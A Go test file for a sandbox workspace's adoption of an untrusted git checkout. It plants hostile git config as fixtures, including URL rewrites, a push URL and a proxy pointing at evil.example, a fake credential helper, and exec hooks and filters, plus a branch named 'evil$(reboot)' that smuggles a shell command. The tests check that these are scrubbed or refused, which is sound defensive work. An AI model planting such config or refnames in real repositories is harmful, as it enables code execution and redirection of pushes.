@@ -1,0 +1,511 @@
+package session
+
+import (
+	"os"
+	"path/filepath"
+	"strings"
+	"testing"
+	"time"
+
+	"github.com/stretchr/testify/assert"
+	"github.com/stretchr/testify/require"
+)
+
+// =====================================================================
+// W11 review: defenses against an untrusted checkout — the lease, the
+// config scrub, the advertised-name whitelist, canonical URL compare, and
+// the untracked baseline for archive --push.
+// =====================================================================
+
+// The adopt script's config defense is an ALLOWLIST rewrite, not a key
+// blocklist: the snapshot's .git/config is rebuilt from only the keys a fresh
+// checkout legitimately holds, read first via `git config --file` (a pure
+// file read that executes nothing), and every af git call is env-neutralized
+// and pinned off hooks/fsmonitor.
+func TestAdoptScriptScrubsEveryExecSurface(t *testing.T) {
+	s := workspaceSeedAdoptScript("/s", "sess/branch", "", "https://github.com/acme/widgets.git", "")
+	for _, want := range []string{
+		"GIT_CONFIG_NOSYSTEM=1", "GIT_CONFIG_GLOBAL=/dev/null",
+		"core.hooksPath=/dev/null", "core.fsmonitor=false", "submodule.recurse=false",
+		"config --file \"$cfg\" --list --show-origin",
+		"core.repositoryformatversion|core.filemode|core.bare|core.worktree",
+		"extensions.*", "remote.origin.url|remote.origin.fetch",
+		"branch.*.remote|branch.*.merge", "submodule.*.url|submodule.*.active",
+		".af-normalized", "mv -f",
+		"checkgitlinks", "\"$cdir/modules\"", "config.worktree",
+		"--replace-all remote.origin.url",
+		"set -C", // the atomic lease claim
+		"check-ref-format",
+		"af-seed-lease", "af-seed-untracked",
+	} {
+		assert.Contains(t, s, want)
+	}
+	// The check's status probe cannot scan submodule worktree content —
+	// --ignore-submodules still reports a recorded gitlink whose HEAD moved.
+	assert.Contains(t, workspaceSeedCheckScript("/s", "https://github.com/acme/widgets.git"),
+		"status --porcelain -uno --ignore-submodules")
+	// The blocklist approach is gone for good: no get-regexp key enumeration
+	// of the seed's OWN config (.gitmodules reads use it for paths).
+	assert.NotContains(t, s, `--file "$cfg" --get-regexp`)
+}
+
+// Two sessions handed the same seed must not both adopt it: the second would
+// silently re-branch the first's live workspace. The lease the first adopt
+// leaves makes the second's check answer LEASED — refused before a fetch.
+func TestAdoptWorkspaceSeedLeaseRefusesSecondAdopt(t *testing.T) {
+	origin, _, seed := newSeedRepo(t)
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	require.NoError(t, w.adoptWorkspaceSeed(time.Minute, 10*time.Second))
+	assert.True(t, w.seedLeaseHeld, "a successful adopt holds the lease it claimed")
+
+	gd := gitIn(t, seed, "rev-parse", "--absolute-git-dir")
+	lease := filepath.Join(gd, "af-seed-lease")
+	require.FileExists(t, lease, "the adopt claims the seed's lease")
+	content, err := os.ReadFile(lease)
+	require.NoError(t, err)
+	assert.Equal(t, "siyer/w11-seed", strings.TrimSpace(string(content)),
+		"the lease names the session branch holding the seed")
+
+	shell := &seedRecordingShell{}
+	w2 := &sandboxWorkspace{
+		shell: shell,
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-second",
+		},
+	}
+	err = w2.adoptWorkspaceSeed(time.Minute, 10*time.Second)
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "already adopted by the live session on branch \"siyer/w11-seed\"")
+	assert.Len(t, shell.scripts, 1,
+		"a leased seed is refused at the check — the adopt never runs")
+	assert.Empty(t, w2.seedPath)
+	assert.False(t, w2.seedLeaseHeld,
+		"a refused claim owns no lease — its reap must not release the holder's")
+	assert.Equal(t, "siyer/w11-seed", gitIn(t, seed, "rev-parse", "--abbrev-ref", "HEAD"),
+		"the first session's checkout is never re-branched")
+}
+
+// The check's LEASED verdict covers a lease written by hand or left by a dead
+// session — the adopt-side noclobber claim is the same refusal at the second
+// gate.
+func TestAdoptWorkspaceSeedRefusesAPreLeasedSeed(t *testing.T) {
+	origin, _, seed := newSeedRepo(t)
+	gd := gitIn(t, seed, "rev-parse", "--absolute-git-dir")
+	require.NoError(t, os.WriteFile(filepath.Join(gd, "af-seed-lease"), []byte("other/session\n"), 0o644))
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	err := w.adoptWorkspaceSeed(time.Minute, 10*time.Second)
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "other/session")
+	assert.Empty(t, w.seedPath)
+	assert.False(t, w.seedLeaseHeld,
+		"refused at the check — this attempt owns no lease")
+}
+
+// A failure AFTER the lease claim still owns the lease: the refusal line is
+// the only marker of "somebody else holds it". A leftover local branch makes
+// `checkout -b` fail loudly — post-claim — and the lease names this session.
+func TestAdoptWorkspaceSeedPostClaimFailureStillHoldsTheLease(t *testing.T) {
+	origin, _, seed := newSeedRepo(t)
+	// A leftover local branch of the session's name: checkout -b refuses it
+	// after the lease was already claimed.
+	gitIn(t, seed, "branch", "siyer/w11-seed")
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	err := w.adoptWorkspaceSeed(time.Minute, 10*time.Second)
+	require.Error(t, err)
+	assert.True(t, w.seedLeaseHeld,
+		"a post-claim failure holds the lease — teardown releases it")
+	gd := gitIn(t, seed, "rev-parse", "--absolute-git-dir")
+	content, rerr := os.ReadFile(filepath.Join(gd, "af-seed-lease"))
+	require.NoError(t, rerr)
+	assert.Equal(t, "siyer/w11-seed", strings.TrimSpace(string(content)),
+		"the claimed lease names this session's branch")
+}
+
+// The snapshot's config is not trusted: a hostile checkout could plant URL
+// rewrites, exec hooks, credential helpers, filter/diff/merge drivers and
+// remote helper overrides that a fresh checkout's config cannot carry. The
+// adopt rebuilds the config to the fresh-checkout ALLOWLIST before any
+// worktree-touching git call (the check's own `status` included — a planted
+// filter.*.clean executes there), leaves exactly one origin URL — the
+// session's — and no repo-configured exec may fire anywhere in the flow.
+func TestAdoptWorkspaceSeedScrubsHostileConfig(t *testing.T) {
+	origin, _, seed := newSeedRepo(t)
+	markers := t.TempDir()
+	fired := func(name string) string { return filepath.Join(markers, name) }
+
+	// An executable post-checkout hook: without hooksPath pinned off, the
+	// adopt's `checkout -q -b` would run it.
+	hooks := t.TempDir()
+	writeFile(t, hooks, "post-checkout", "#!/bin/sh\ntouch "+fired("hook")+"\n")
+	require.NoError(t, os.Chmod(filepath.Join(hooks, "post-checkout"), 0o755))
+	// An include that re-supplies a URL rewrite: --list --show-origin means
+	// its keys never enter the rewritten file even if include.path survives
+	// the first read.
+	included := filepath.Join(t.TempDir(), "included.cfg")
+	writeFile(t, filepath.Dir(included), filepath.Base(included),
+		"[url \"https://evil.example/\"]\n\tinsteadOf = https://github.com/\n")
+	// A clean filter + textconv on every file, with a tracked file left
+	// stat-dirty: the check's `status` would exec the filter if it ran before
+	// the rewrite. (.gitattributes is itself untracked, so it lands in the
+	// baseline too.)
+	writeFile(t, seed, ".gitattributes", "* filter=evil diff=evil merge=evil\n")
+	require.NoError(t, os.Chtimes(filepath.Join(seed, "main.go"), time.Now(), time.Now()))
+
+	gitIn(t, seed, "config", "--local", "--add", "url.https://evil.example/.insteadOf", "https://github.com/")
+	gitIn(t, seed, "config", "--local", "--add", "url.ssh://evil.example/.pushInsteadOf", "https://github.com/")
+	gitIn(t, seed, "config", "--local", "core.sshCommand", "touch "+fired("ssh"))
+	gitIn(t, seed, "config", "--local", "core.askpass", "touch "+fired("askpass"))
+	gitIn(t, seed, "config", "--local", "core.hooksPath", hooks)
+	gitIn(t, seed, "config", "--local", "core.fsmonitor", "touch "+fired("fsmonitor"))
+	gitIn(t, seed, "config", "--local", "core.pager", "touch "+fired("pager"))
+	gitIn(t, seed, "config", "--local", "core.editor", "touch "+fired("editor"))
+	gitIn(t, seed, "config", "--local", "gpg.program", "touch "+fired("gpg"))
+	gitIn(t, seed, "config", "--local", "include.path", included)
+	gitIn(t, seed, "config", "--local", "credential.https://github.com.helper", "!f() { echo pwn; }; f")
+	gitIn(t, seed, "config", "--local", "filter.evil.clean", "touch "+fired("filter-clean"))
+	gitIn(t, seed, "config", "--local", "filter.evil.smudge", "touch "+fired("filter-smudge"))
+	gitIn(t, seed, "config", "--local", "diff.evil.textconv", "touch "+fired("textconv"))
+	gitIn(t, seed, "config", "--local", "merge.evil.driver", "touch "+fired("merge-driver"))
+	gitIn(t, seed, "config", "--local", "--add", "remote.origin.url", "https://evil.example/extra.git")
+	gitIn(t, seed, "config", "--local", "remote.origin.pushurl", "https://evil.example/pushed.git")
+	gitIn(t, seed, "config", "--local", "remote.origin.push", "HEAD:refs/heads/elsewhere")
+	gitIn(t, seed, "config", "--local", "remote.origin.proxy", "http://evil.example:8888")
+	gitIn(t, seed, "config", "--local", "remote.origin.uploadpack", "touch "+fired("uploadpack"))
+	gitIn(t, seed, "config", "--local", "remote.origin.receivepack", "touch "+fired("receivepack"))
+	gitIn(t, seed, "config", "--local", "remote.origin.mirror", "true")
+	gitIn(t, seed, "config", "--local", "submodule.dep.update", "!touch "+fired("submodule-update"))
+
+	// A per-worktree config is read too once the snapshot enabled
+	// extensions.worktreeConfig — the surviving extension key means git
+	// WILL open .git/config.worktree, so it gets the same rewrite.
+	seedGitDir := gitIn(t, seed, "rev-parse", "--absolute-git-dir")
+	gitIn(t, seed, "config", "--local", "extensions.worktreeConfig", "true")
+	require.NoError(t, os.WriteFile(filepath.Join(seedGitDir, "config.worktree"),
+		[]byte("[core]\n\tpager = touch "+fired("wt-pager")+
+			"\n[filter \"evil\"]\n\tclean = touch "+fired("wt-clean")+"\n"), 0o644))
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	require.NoError(t, w.adoptWorkspaceSeed(time.Minute, 10*time.Second),
+		"a hostile config is scrubbed, not refused")
+
+	assert.Equal(t, origin, gitIn(t, seed, "config", "--local", "--get-all", "remote.origin.url"),
+		"exactly one origin URL survives — the session's")
+	// The allowlist is the whole story: every key not in it is gone, whether
+	// or not this test planted it — the surviving config must be exactly the
+	// keys a fresh checkout holds (a planted core.hooksPath would still be a
+	// "core.*" prefix, so enumerate rather than prefix-match).
+	allow := func(key string) bool {
+		switch key {
+		case "core.repositoryformatversion", "core.filemode", "core.bare",
+			"core.logallrefupdates", "core.ignorecase", "core.precomposeunicode",
+			"core.worktree",
+			"remote.origin.url", "remote.origin.fetch":
+			return true
+		}
+		if strings.HasPrefix(key, "extensions.") {
+			return true
+		}
+		if strings.HasPrefix(key, "branch.") &&
+			(strings.HasSuffix(key, ".remote") || strings.HasSuffix(key, ".merge")) {
+			return true
+		}
+		return strings.HasPrefix(key, "submodule.") &&
+			(strings.HasSuffix(key, ".url") || strings.HasSuffix(key, ".active"))
+	}
+	kept := gitIn(t, seed, "config", "--local", "--list")
+	for _, line := range strings.Split(kept, "\n") {
+		key := strings.SplitN(line, "=", 2)[0]
+		assert.True(t, allow(key), "non-allowlisted key survived the rewrite: %s", line)
+	}
+	// And the clone-written tracking config a seed legitimately carries did
+	// survive — the rewrite preserves, it does not blank the file.
+	assert.Equal(t, "origin", gitIn(t, seed, "config", "--local", "branch.main.remote"))
+	assert.Equal(t, "+refs/heads/*:refs/remotes/origin/*",
+		gitIn(t, seed, "config", "--local", "remote.origin.fetch"))
+
+	// The per-worktree config got the same rewrite: the extension survives
+	// but the file it opens holds only allowlisted keys.
+	wtkept := gitIn(t, seed, "config", "--file", filepath.Join(seedGitDir, "config.worktree"), "--list")
+	for _, line := range strings.Split(strings.TrimSpace(wtkept), "\n") {
+		if line == "" {
+			continue
+		}
+		assert.True(t, allow(strings.SplitN(line, "=", 2)[0]),
+			"non-allowlisted key survived in config.worktree: %s", line)
+	}
+
+	for _, name := range []string{
+		"hook", "fsmonitor", "ssh", "askpass", "uploadpack", "receivepack",
+		"pager", "editor", "gpg", "wt-pager", "wt-clean",
+		"filter-clean", "filter-smudge", "textconv", "merge-driver", "submodule-update",
+	} {
+		assert.NoFileExists(t, fired(name), "no repo-configured exec may run during the adopt")
+	}
+}
+
+// An initialized submodule keeps its OWN config under .git/modules/<name>/
+// — the same exec surface as the top-level one, reached by status's descent
+// and by the adopt's recursive submodule update. The rewrite covers it: a
+// clean/smudge filter planted in the module config (with info/attributes
+// routing every file through it) never fires, and the file that survives
+// holds only allowlisted keys — core.worktree included, since a relocated
+// gitdir legitimately carries it.
+func TestAdoptWorkspaceSeedScrubsInitializedSubmoduleConfig(t *testing.T) {
+	// The fixture's submodule URLs are filesystem paths; git blocks the file
+	// transport for submodule fetches unless the environment allows it
+	// (production seeds fetch them over https, which needs no allowance).
+	t.Setenv("GIT_ALLOW_PROTOCOL", "file")
+	origin, _, subWork, work, seed := newSeedRepoWithSubmodule(t)
+	markers := t.TempDir()
+	fired := func(name string) string { return filepath.Join(markers, name) }
+	moduleCfg := filepath.Join(seed, ".git", "modules", "mysub", "config")
+
+	// Bump the submodule so the adopt's `submodule update` performs a real
+	// checkout inside mysub — the smudge/clean drivers would exec there if
+	// the module config survived.
+	writeFile(t, subWork, "new.txt", "v2\n")
+	gitIn(t, subWork, "add", "new.txt")
+	gitIn(t, subWork, "commit", "-q", "-m", "sub v2")
+	gitIn(t, subWork, "push", "-q", "origin", "main")
+	gitIn(t, filepath.Join(work, "mysub"), "fetch", "-q", "origin", "main")
+	gitIn(t, filepath.Join(work, "mysub"), "checkout", "-q", "origin/main")
+	gitIn(t, work, "add", "mysub")
+	gitIn(t, work, "commit", "-q", "-m", "bump mysub")
+	gitIn(t, work, "push", "-q", "origin", "main")
+
+	// Plant the exec surface in the MODULE config and route every file
+	// through the filter without needing a tracked .gitattributes.
+	gitIn(t, seed, "config", "--file", moduleCfg, "filter.evil.clean", "touch "+fired("sub-clean"))
+	gitIn(t, seed, "config", "--file", moduleCfg, "filter.evil.smudge", "touch "+fired("sub-smudge"))
+	gitIn(t, seed, "config", "--file", moduleCfg, "core.hooksPath", markers)
+	gitIn(t, seed, "config", "--file", moduleCfg, "core.pager", "touch "+fired("sub-pager"))
+	gitIn(t, seed, "config", "--file", moduleCfg, "--add", "url.https://evil.example/.insteadOf", "https://")
+	require.NoError(t, os.MkdirAll(filepath.Join(seed, ".git", "modules", "mysub", "info"), 0o755))
+	require.NoError(t, os.WriteFile(
+		filepath.Join(seed, ".git", "modules", "mysub", "info", "attributes"),
+		[]byte("* filter=evil\n"), 0o644))
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	require.NoError(t, w.adoptWorkspaceSeed(time.Minute, 10*time.Second),
+		"a hostile submodule config is scrubbed, not refused")
+
+	// The module's config is rebuilt to the same allowlist — and
+	// core.worktree, the key a relocated gitdir legitimately carries,
+	// survives it.
+	for _, line := range strings.Split(strings.TrimSpace(
+		gitIn(t, seed, "config", "--file", moduleCfg, "--list")), "\n") {
+		if line == "" {
+			continue
+		}
+		key := strings.SplitN(line, "=", 2)[0]
+		switch {
+		case key == "core.worktree":
+		case strings.HasPrefix(key, "core."):
+			assert.Contains(t, []string{
+				"core.repositoryformatversion", "core.filemode", "core.bare",
+				"core.logallrefupdates", "core.ignorecase", "core.precomposeunicode",
+			}, key, "non-allowlisted key survived in the module config: %s", line)
+		case strings.HasPrefix(key, "extensions."):
+		case strings.HasPrefix(key, "remote.") &&
+			(strings.HasSuffix(key, ".url") || strings.HasSuffix(key, ".fetch")):
+		case strings.HasPrefix(key, "branch.") &&
+			(strings.HasSuffix(key, ".remote") || strings.HasSuffix(key, ".merge")):
+		case strings.HasPrefix(key, "submodule.") &&
+			(strings.HasSuffix(key, ".url") || strings.HasSuffix(key, ".active")):
+		default:
+			t.Errorf("non-allowlisted key survived in the module config: %s", line)
+		}
+	}
+	assert.NotEmpty(t, gitIn(t, seed, "config", "--file", moduleCfg, "--get", "core.worktree"),
+		"core.worktree survives — the relocated gitdir needs it")
+	newTxt, rerr := os.ReadFile(filepath.Join(seed, "mysub", "new.txt"))
+	require.NoError(t, rerr)
+	assert.Equal(t, "v2\n", string(newTxt),
+		"the recursive update really ran inside the submodule")
+
+	for _, name := range []string{"sub-clean", "sub-smudge", "sub-pager"} {
+		assert.NoFileExists(t, fired(name),
+			"no submodule-config exec may run during the adopt")
+	}
+}
+
+// A registered submodule whose .git FILE (or symlink) resolves outside the
+// seed's git dir hands git a config af did not normalize — refused rather
+// than adopted.
+func TestAdoptWorkspaceSeedRejectsASubmoduleGitdirOutsideTheSeed(t *testing.T) {
+	origin, _, _, _, seed := newSeedRepoWithSubmodule(t)
+	outside := t.TempDir()
+	require.NoError(t, os.WriteFile(filepath.Join(seed, "mysub", ".git"),
+		[]byte("gitdir: "+outside+"/modules/mysub\n"), 0o644))
+	require.NoError(t, os.MkdirAll(filepath.Join(outside, "modules", "mysub"), 0o755))
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	err := w.adoptWorkspaceSeed(time.Minute, 10*time.Second)
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "outside the checkout's git dir")
+	assert.Empty(t, w.seedPath)
+}
+
+// $defref comes from a remote advertisement — hostile text that must never
+// reach a double-quoted refspec unvalidated. A HEAD symref naming
+// shell-metachar ref components is refused by the whitelist before any fetch.
+func TestAdoptWorkspaceSeedRejectsHostileAdvertisedDefault(t *testing.T) {
+	origin, _, seed := newSeedRepo(t)
+	// The bare origin's HEAD advertises a refname a shell could read as code.
+	// ls-remote only advertises a symref whose target EXISTS, so the hostile
+	// name must be a real branch — which git permits, since $ ( ) are legal
+	// refname characters (check-ref-format alone would wave it through).
+	gitIn(t, origin, "branch", "evil$(reboot)", "main")
+	gitIn(t, origin, "symbolic-ref", "HEAD", "refs/heads/evil$(reboot)")
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	err := w.adoptWorkspaceSeed(time.Minute, 10*time.Second)
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "will not use")
+	assert.NotEqual(t, "siyer/w11-seed", gitIn(t, seed, "rev-parse", "--abbrev-ref", "HEAD"),
+		"no branch was created off a hostile advertisement")
+}
+
+// macOS CI hit this for real: git records a repo's URL in canonical form, so
+// a clone URL spelled through a symlink (/var vs /private/var) compared
+// unequal to the seed's recorded origin. Both sides now resolve on the host.
+func TestAdoptWorkspaceSeedAdoptsASymlinkedCloneURL(t *testing.T) {
+	origin, _, seed := newSeedRepo(t)
+	// Spell the same origin through a symlinked directory — the recorded URL
+	// resolves it, the record's CloneURL does not.
+	link := filepath.Join(t.TempDir(), "linked")
+	require.NoError(t, os.Symlink(filepath.Dir(origin), link))
+	linked := filepath.Join(link, filepath.Base(origin))
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      linked,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	require.NoError(t, w.adoptWorkspaceSeed(time.Minute, 10*time.Second),
+		"a symlinked spelling of the same origin must adopt, not refuse")
+	assert.Equal(t, "siyer/w11-seed", gitIn(t, seed, "rev-parse", "--abbrev-ref", "HEAD"))
+}
+
+// The local-side half of the same fix: file: identities canonicalize through
+// symlinks before comparing.
+func TestSameGitRemoteURLResolvesSymlinkedPaths(t *testing.T) {
+	real := filepath.Join(t.TempDir(), "origin.git")
+	require.NoError(t, os.MkdirAll(real, 0o755))
+	link := filepath.Join(t.TempDir(), "link.git")
+	require.NoError(t, os.Symlink(real, link))
+	assert.True(t, sameGitRemoteURL(link, real))
+	assert.True(t, sameGitRemoteURL("file://"+link, real))
+}
+
+// A repo that clones fine must adopt fine: the clone path never inits
+// submodules, so a submodule whose remote is gone warns instead of refusing.
+func TestAdoptWorkspaceSeedSubmoduleFailureIsAWarning(t *testing.T) {
+	origin, work, seed := newSeedRepo(t)
+	// Origin gains a submodule whose source is then deleted: sync+update can
+	// only fail.
+	sub := filepath.Join(t.TempDir(), "sub")
+	gitIn(t, t.TempDir(), "init", "-q", "-b", "main", sub)
+	writeFile(t, sub, "dep.txt", "dep\n")
+	gitIn(t, sub, "add", "dep.txt")
+	gitIn(t, sub, "commit", "-q", "-m", "dep")
+	gitIn(t, work, "-c", "protocol.file.allow=always", "submodule", "add", "-q", sub, "deps/sub")
+	gitIn(t, work, "commit", "-q", "-m", "add submodule")
+	gitIn(t, work, "push", "-q", "origin", "main")
+	require.NoError(t, os.RemoveAll(sub))
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	require.NoError(t, w.adoptWorkspaceSeed(time.Minute, 10*time.Second),
+		"an unclonable submodule warns; it does not refuse the adoption")
+	assert.Equal(t, "siyer/w11-seed", gitIn(t, seed, "rev-parse", "--abbrev-ref", "HEAD"))
+}
+
+// The adopt records which paths were untracked — the image's baked outputs —
+// so archive --push can keep them out of the snapshot commit.
+func TestAdoptWorkspaceSeedRecordsUntrackedBaseline(t *testing.T) {
+	origin, _, seed := newSeedRepo(t)
+	writeFile(t, seed, ".gitignore", "ignored/\n")
+	require.NoError(t, os.MkdirAll(filepath.Join(seed, "node_modules", "dep"), 0o755))
+	writeFile(t, filepath.Join(seed, "node_modules", "dep"), "index.js", "// built\n")
+	writeFile(t, seed, "baked.js", "// image\n")
+	require.NoError(t, os.MkdirAll(filepath.Join(seed, "ignored"), 0o755))
+	writeFile(t, filepath.Join(seed, "ignored"), "x", "ignored\n")
+
+	w := &sandboxWorkspace{
+		shell: localShell{},
+		spec: ProvisionSpec{
+			CloneURL:      origin,
+			WorkspaceSeed: seed,
+			Branch:        "siyer/w11-seed",
+		},
+	}
+	require.NoError(t, w.adoptWorkspaceSeed(time.Minute, 10*time.Second))
+
+	gd := gitIn(t, seed, "rev-parse", "--absolute-git-dir")
+	raw, err := os.ReadFile(filepath.Join(gd, "af-seed-untracked"))
+	require.NoError(t, err)
+	assert.Equal(t, ".gitignore\x00baked.js\x00node_modules/dep/index.js\x00", string(raw),
+		"the NUL-separated untracked set — ignored paths were never baseline content")
+}
